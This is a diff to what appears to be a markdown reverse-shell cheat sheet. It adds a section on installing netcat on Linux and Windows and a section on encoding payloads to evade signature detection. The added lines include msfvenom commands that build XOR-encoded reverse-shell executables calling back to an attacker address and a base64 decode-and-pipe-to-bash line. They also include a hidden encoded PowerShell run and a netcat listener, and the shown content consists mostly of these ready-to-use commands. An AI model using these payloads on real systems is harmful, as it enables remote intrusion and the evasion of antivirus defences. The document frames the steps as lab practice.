@@ -22,6 +22,8 @@
 - [5. Reverse Shell](#5-reverse-shell)
 - [6. Encrypted Connections (Ncat / OpenSSL)](#6-encrypted-connections-ncat--openssl)
 - [7. Direct Payload Generation (One-Liners & msfvenom)](#7-direct-payload-generation-one-liners--msfvenom)
+- [8. Install Netcat (If Missing)](#8-install-netcat-if-missing)
+- [9. Payload Encoding (Static Signature Evasion)](#9-payload-encoding-static-signature-evasion)
 - [⚠️ Disclaimer](#️-disclaimer)
 
 ---
@@ -223,6 +225,64 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.1.10 LPORT=4444 -f exe -
 
 ```bash
 msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.168.1.10 LPORT=4444 -f elf -o shell.elf
+```
+
+---
+
+## 8. Install Netcat (If Missing)
+
+Check and install Netcat automatically without errors if it is not already installed.
+
+**Target / Attacker (Linux — Kali):**
+
+```bash
+command -v nc >/dev/null 2>&1 || (sudo apt update && sudo apt install -y netcat-traditional)
+```
+
+**Target / Attacker (Windows):**
+
+```powershell
+$d = "C:\Tools\nc"; New-Item -ItemType Directory -Force -Path $d | Out-Null; Invoke-WebRequest -Uri "https://nmap.org/dist/ncat-portable-5.59BETA1.zip" -OutFile "$env:TEMP\nc.zip"; Expand-Archive -Path "$env:TEMP\nc.zip" -DestinationPath $d -Force
+```
+
+---
+
+## 9. Payload Encoding (Static Signature Evasion)
+
+Encode the payload before delivery to alter static byte signatures in controlled lab testing.
+
+**Attacker (Generate & Encode Payload):**
+
+Windows Raw Encoded Payload (`.bin`):
+
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.1.10 LPORT=4444 -e x64/xor_dynamic -i 3 -f raw -o payload.bin
+```
+
+Windows Encoded Executable (`.exe`):
+
+```bash
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.1.10 LPORT=4444 -e x64/xor_dynamic -i 3 -f exe -o shell_enc.exe
+```
+
+**Target (Receive & Run in Lab):**
+
+Linux (Decode & Execute Base64 Command):
+
+```bash
+echo "<BASE64_STRING>" | base64 -d | bash
+```
+
+Windows (Run Encoded PowerShell Command):
+
+```powershell
+powershell -NoP -NonI -W Hidden -EncodedCommand <BASE64_STRING>
+```
+
+**Attacker (Catch Connection):**
+
+```bash
+nc -lvnp 4444
 ```
 
 ---
